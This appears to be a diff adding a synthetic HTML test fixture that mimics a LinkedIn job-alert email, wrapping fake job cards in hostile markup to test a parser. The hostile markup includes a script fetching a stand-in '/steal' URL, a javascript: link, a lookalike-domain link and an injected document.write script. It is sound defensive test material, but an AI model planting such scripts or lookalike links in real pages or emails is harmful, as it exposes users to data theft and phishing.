@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>Your job alert</title>
+<script>fetch("https://evil.example.invalid/steal")</script></head>
+<body>
+<!-- Synthetic fixture with hostile and odd markup around real-format cards. Every name, id and place is made up. -->
+<table><tr><td>
+  <a href="https://evil.example.invalid/jobs/view/4199999999">Not a LinkedIn job</a>
+  <a href="http://www.linkedin.com/jobs/view/4199999998">Plain http, not trusted</a>
+  <a href="javascript:alert(1)">Script link</a>
+  <a href="https://www.linkedin.com.evil.example.invalid/jobs/view/4199999997">Lookalike host</a>
+</td></tr>
+<tr><td>
+  <a href="https://uk.linkedin.com/comm/jobs/view/4100000005/?trackingId=x">
+    <img src="https://media.example.invalid/c.png" alt="Contoso"></a>
+  <a href="https://uk.linkedin.com/comm/jobs/view/4100000005/?trackingId=y"><span>Machine</span> <b>Learning</b>&#8203; Engineer, Graduate</a>
+  <div><span>Contoso Analytics</span> <span>·</span> <span>Cambridge, England, United Kingdom</span></div>
+  <script>document.write("Injected Company")</script>
+  <div>Reposted 2 weeks ago</div>
+</td></tr>
+<tr><td>
+  <a href="https://www.linkedin.com/comm/jobs/view/4100000006">View job</a>
+  <a href="https://www.linkedin.com/comm/jobs/view/4100000006">Security Analyst&#x0007;</a>
+  <p>Tailspin Toys · Bristol, England, United Kingdom</p>
+</td></tr>
+</table>
+</body></html>
